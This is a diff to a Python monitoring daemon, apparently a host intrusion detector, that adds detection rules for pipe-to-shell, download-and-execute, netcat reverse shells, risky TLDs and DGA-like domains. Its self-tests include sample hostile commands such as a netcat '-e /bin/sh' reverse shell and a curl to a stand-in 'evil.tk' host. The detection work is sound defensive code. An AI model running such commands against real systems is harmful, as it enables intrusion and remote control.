@@ -311,6 +311,104 @@ def check_external_rules():
                          "; ".join(sorted(set(hits))[:5]))
 
 
+# ========== Command & URL mencurigakan ==========
+_URL_RE = re.compile(r"(?i)\bhttps?://([^\s/\"'<>]+)")
+_SUSPECT_TLD = (".tk", ".ml", ".ga", ".cf", ".gq", ".top", ".xyz", ".click",
+                ".work", ".rest", ".onion")
+
+# (pola pada argv, label, severity) — urut dari paling berbahaya
+_CMD_PATTERNS = [
+    (re.compile(r"(?i)\|\s*(?:ba|da|z|k)?sh\b"), "pipe ke shell", "high"),
+    (re.compile(r"(?i)\b(?:base64|xxd)\b[^|]*\|\s*(?:ba|z)?sh"), "decode lalu eksekusi", "high"),
+    (re.compile(r"(?i)\bnc(?:at)?\b[^\n]*\s-e\b"), "netcat -e (reverse shell)", "high"),
+    (re.compile(r"(?i)\b(?:curl|wget)\b[^\n]*\|\s*(?:ba|z)?sh"), "download lalu eksekusi", "high"),
+    (re.compile(r"(?i)\b(?:curl|wget)\b[^\n]*\s(?:-o|--output|-O)\s*\S*(?:/tmp|/dev/shm|/var/tmp|/run)/"),
+     "download ke dir temporer", "medium"),
+    (re.compile(r"(?i)\bchmod\s+[0-7]*x[0-7]*\b[^\n]*/tmp/"), "chmod +x di /tmp", "medium"),
+    (re.compile(r"(?i)\b(?:wget|curl)\b[^\n]*\s(?:-k|--no-check-certificate|--insecure)\b"),
+     "abaikan verifikasi TLS", "low"),
+]
+
+
+def _dga_like(host):
+    """Domain panjang dengan banyak digit / sedikit vokal -> indikasi DGA."""
+    label = host.split(".")[0]
+    if len(label) < 12:
+        return False
+    digits = sum(c.isdigit() for c in label)
+    vowels = sum(c in "aeiou" for c in label)
+    return digits / len(label) > 0.25 or vowels / len(label) < 0.15
+
+
+_RANK = {"high": 3, "medium": 2, "low": 1}
+
+
+def check_suspicious_command():
+    """Command tak biasa dari argv: pipe ke shell, download payload, eksekusi di /tmp.
+
+    Ambil yang paling berbahaya dalam jendela; cooldown add_alert meredam sisanya.
+    """
+    allow = rules.load_allowlist()["procs"]
+    best = None
+    for e in db.recent_exec_events(15):
+        if (e.get("comm") or "") in allow:
+            continue
+        argv = (e.get("argv") or "").strip()
+        if not argv:
+            continue
+        for rx, label, sev in _CMD_PATTERNS:
+            if rx.search(argv):
+                if best is None or _RANK[sev] > best[0]:
+                    best = (_RANK[sev], sev, label, f"{e.get('comm')}: {argv[:300]}")
+                break
+    if best:
+        _, sev, label, detail = best
+        db.add_alert(sev, "suspicious_command",
+                     translations.fmt("alert_suspicious_cmd", label=label), detail)
+
+
+def check_suspicious_url():
+    """URL mencurigakan di argv: cocok IoC, IP mentah, TLD abuse, atau domain acak (DGA)."""
+    iocs = rules.load_iocs()
+    best = None
+    for e in db.recent_exec_events(15):
+        argv = e.get("argv") or ""
+        for raw in _URL_RE.findall(argv):
+            host = raw.split("@")[-1].split(":")[0].lower()
+            if not host:
+                continue
+            if host in iocs["domains"] or any(rx.search(host) for rx in iocs["regex"]):
+                rank, sev, reason = 4, "high", "cocok threat-intel"
+            elif _valid_ip(host):
+                rank, sev, reason = 3, "high", "URL memakai IP mentah"
+            elif host.endswith(_SUSPECT_TLD):
+                rank, sev, reason = 2, "medium", "TLD berisiko tinggi"
+            elif _dga_like(host):
+                rank, sev, reason = 1, "medium", "domain tampak acak (DGA)"
+            else:
+                continue
+            if best is None or rank > best[0]:
+                best = (rank, sev, host, reason, f"{e.get('comm')}: {argv[:300]}")
+    if best:
+        _, sev, host, reason, detail = best
+        db.add_alert(sev, "suspicious_url",
+                     translations.fmt("alert_suspicious_url", host=host, reason=reason), detail)
+
+
+def check_ioc_connection():
+    """Koneksi keluar ke IP yang ada di daftar threat-intel lokal."""
+    ips = rules.load_iocs()["ips"]
+    if not ips:
+        return
+    for c in db.recent_connections_since(15):
+        h = _host(c["peer"])
+        if h in ips:
+            db.add_alert("high", "ioc_connection",
+                         translations.fmt("alert_ioc_conn", ip=h, proc=c.get("proc") or "?"),
+                         f"{c.get('proc')} -> {c['peer']}")
+            return
+
+
 # ========== Respons aktif ==========
 _BLOCK_CHAIN = "NW_BLOCK"
 
@@ -447,6 +545,9 @@ def tick():
     check_sudo_burst()
     check_conn_spike()
     check_external_rules()
+    check_suspicious_command()
+    check_suspicious_url()
+    check_ioc_connection()
     notify_new_alerts()
 
 
@@ -472,4 +573,16 @@ def run_forever():
     """Mode daemon (NW_ROLE=collector): jalankan loop di thread utama."""
     start()
     _loop()
+
+
+if __name__ == "__main__":
+    assert _dga_like("a1b2c3d4e5f6g7h8.top"), "DGA panjang+digit harus kena"
+    assert not _dga_like("www.google.com"), "domain normal tidak boleh kena"
+    assert _CMD_PATTERNS[0][0].search("echo x | bash"), "pipe ke shell"
+    assert _CMD_PATTERNS[2][0].search("nc -e /bin/sh 1.2.3.4 4444"), "netcat -e"
+    assert not _CMD_PATTERNS[0][0].search("ls -la"), "command biasa"
+    raw = _URL_RE.findall("curl http://user:pw@evil.tk:8080/a")[0]
+    assert raw.split("@")[-1].split(":")[0] == "evil.tk", "ekstraksi host"
+    assert _valid_ip("203.0.113.9") and not _valid_ip("evil.tk")
+    print("[ok] monitor.py heuristik command/url valid")
 
